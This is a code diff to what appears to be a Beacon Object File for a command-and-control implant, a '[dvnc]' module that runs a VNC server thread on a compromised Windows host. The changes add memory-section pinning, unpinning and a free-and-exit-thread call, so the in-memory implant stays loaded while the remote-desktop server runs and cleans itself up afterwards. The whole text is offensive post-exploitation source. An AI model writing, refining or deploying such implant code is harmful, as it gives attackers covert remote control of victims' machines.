@@ -43,7 +43,9 @@
 
 extern void BeaconOutput(int type, const char *data, int len);
 extern void BeaconPrintf(int type, const char *fmt, ...);
-extern void BofPinSections(void);
+extern unsigned int BofPinSections(void);
+extern void BofUnpinSections(unsigned int id);
+extern void BofFreeSectionsAndExitThread(unsigned int id, unsigned int code);
 
 extern void *__imp_WSAStartup;
 extern void *__imp_WSASocketA;
@@ -140,6 +142,7 @@ typedef struct
     unsigned short *previous;
     char password[16];
     char event_name[64];
+    unsigned int pin_id;
 } vnc_ctx_t;
 
 static void *heap_get(SIZE_T size)
@@ -1060,6 +1063,7 @@ static void serve_client(SOCKET client, vnc_ctx_t *ctx)
 static DWORD WINAPI vnc_server_thread(void *arg)
 {
     vnc_ctx_t *ctx = (vnc_ctx_t *)arg;
+    unsigned int pin_id = ctx ? ctx->pin_id : 0;
     api_t *api = &ctx->api;
     wait_for_object_t wait_fn = (wait_for_object_t)api->wait_for_single_object;
     HANDLE stop_event = NULL;
@@ -1073,6 +1077,7 @@ static DWORD WINAPI vnc_server_thread(void *arg)
         heap_drop(ctx->previous);
         ((closesocket_t)__imp_closesocket)(ctx->listener);
         heap_drop(ctx);
+        BofFreeSectionsAndExitThread(pin_id, 0);
         return 0;
     }
     while (1)
@@ -1101,6 +1106,7 @@ static DWORD WINAPI vnc_server_thread(void *arg)
     heap_drop(ctx->previous);
     heap_drop(ctx);
     BeaconPrintf(CALLBACK_OUTPUT, "[dvnc] vnc server stopped\n");
+    BofFreeSectionsAndExitThread(pin_id, 0);
     return 0;
 }
 
@@ -1231,11 +1237,21 @@ static void go_serve(const char *args)
         return;
     }
 
-    BofPinSections();
+    ctx->pin_id = BofPinSections();
+    if (!ctx->pin_id)
+    {
+        BeaconPrintf(CALLBACK_ERROR, "[dvnc] section pin failed\n");
+        ((closesocket_t)__imp_closesocket)(ctx->listener);
+        heap_drop(ctx->frame);
+        heap_drop(ctx->previous);
+        heap_drop(ctx);
+        return;
+    }
     thread = ((make_thread_t)__imp_CreateThread)(NULL, 0, vnc_server_thread, ctx, 0, NULL);
     if (!thread)
     {
         BeaconPrintf(CALLBACK_ERROR, "[dvnc] CreateThread failed\n");
+        BofUnpinSections(ctx->pin_id);
         ((closesocket_t)__imp_closesocket)(ctx->listener);
         heap_drop(ctx->frame);
         heap_drop(ctx->previous);
